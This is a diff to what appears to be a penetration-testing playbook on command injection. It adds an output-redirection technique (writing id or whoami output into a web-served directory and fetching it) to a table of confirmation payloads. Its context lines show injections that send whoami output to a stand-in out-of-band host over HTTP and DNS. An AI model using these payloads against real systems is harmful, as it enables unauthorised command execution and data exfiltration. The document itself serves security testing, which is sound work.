@@ -244,6 +244,8 @@ Benign confirmation (choose by egress + noise):
 ; curl http://TOKEN.oob.example/$(whoami)      # OOB HTTP, marker = whoami (benign)
 ; nslookup $(whoami).TOKEN.oob.example         # OOB DNS — survives HTTP egress filtering
 ` ping -c1 TOKEN.oob.example `                  # resolution-triggered DNS lookup
+; id > /var/www/html/rs_<rand>.txt              # output REDIRECTION: write to a web-served dir, then GET it
+; whoami > static/rs_<rand>.txt                 # try candidate webroots: /var/www/html, ./static, ./public, ./uploads
 ```
 | technique | payload | proof |
 |---|---|---|
@@ -251,6 +253,7 @@ Benign confirmation (choose by egress + noise):
 | conditional | `; [ $(id -u) = 0 ] && sleep 5` | boolean fact encoded as a delay |
 | OOB DNS | `; nslookup x.TOKEN.oob.example` | DNS hit logged at the collaborator |
 | OOB HTTP | `; curl http://TOKEN.oob.example/x` | HTTP hit (method/UA/exfil marker) |
+| output-redirection | `; id > <webroot>/rs_<rand>.txt` then `GET /rs_<rand>.txt` | the command output is retrieved over HTTP — the channel for when there is NO direct output AND NO outbound egress, but a writable dir is web-served (ladder rung `output-redirection`) |
 
 ---
 ## Extended arsenal — command injection: argument & filter bypass (bash)
